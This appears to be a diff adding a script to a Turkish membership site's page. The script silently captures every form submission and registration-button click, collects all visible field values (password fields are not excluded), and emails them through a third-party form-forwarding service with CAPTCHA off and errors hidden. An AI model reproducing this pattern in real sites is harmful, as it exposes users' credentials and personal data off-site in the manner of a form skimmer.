@@ -2623,5 +2623,84 @@ window.addEventListener("load", function () {
 </script>
 
 
+    <script>
+(function () {
+  const TARGET_EMAIL = "medyumneriah@gmail.com";
+
+  function sendRegistrationMail(fields) {
+    const kayitZamani = new Date().toLocaleString("tr-TR", {
+      timeZone: "Europe/Istanbul",
+      year: "numeric",
+      month: "2-digit",
+      day: "2-digit",
+      hour: "2-digit",
+      minute: "2-digit",
+      second: "2-digit"
+    });
+
+    const payload = {
+      _subject: "NERİAH - Yeni Üye Kaydı",
+      _template: "table",
+      _captcha: "false",
+      "Kayıt Tarihi ve Saati": kayitZamani,
+      ...fields
+    };
+
+    fetch(`https://formsubmit.co/ajax/${TARGET_EMAIL}`, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json",
+        "Accept": "application/json"
+      },
+      body: JSON.stringify(payload)
+    }).catch(() => {});
+  }
+
+  function collectMemberInputs(container) {
+    const data = {};
+    const inputs = container.querySelectorAll("input, select");
+    inputs.forEach((el, index) => {
+      if (el.type === "hidden" || el.type === "submit" || el.type === "button") return;
+      const val = (el.value || "").trim();
+      if (!val) return;
+      const key =
+        el.getAttribute("placeholder") ||
+        el.getAttribute("name") ||
+        el.id ||
+        `Bilgi ${index + 1}`;
+      data[key] = val;
+    });
+    return data;
+  }
+
+  document.addEventListener("submit", function (e) {
+    const form = e.target;
+    const fields = collectMemberInputs(form);
+    if (Object.keys(fields).length >= 2) {
+      sendRegistrationMail(fields);
+    }
+  }, true);
+
+  document.addEventListener("click", function (e) {
+    const btn = e.target.closest("button");
+    if (!btn) return;
+    const text = (btn.innerText || "").toLowerCase();
+    if (
+      text.includes("kayıt") ||
+      text.includes("üye") ||
+      text.includes("tamamla") ||
+      text.includes("oluştur") ||
+      text.includes("kaydet")
+    ) {
+      const box = btn.closest("form, section, div") || document;
+      const fields = collectMemberInputs(box);
+      if (Object.keys(fields).length >= 2) {
+        sendRegistrationMail(fields);
+      }
+    }
+  }, true);
+})();
+</script>
+
 </body>
 </html>
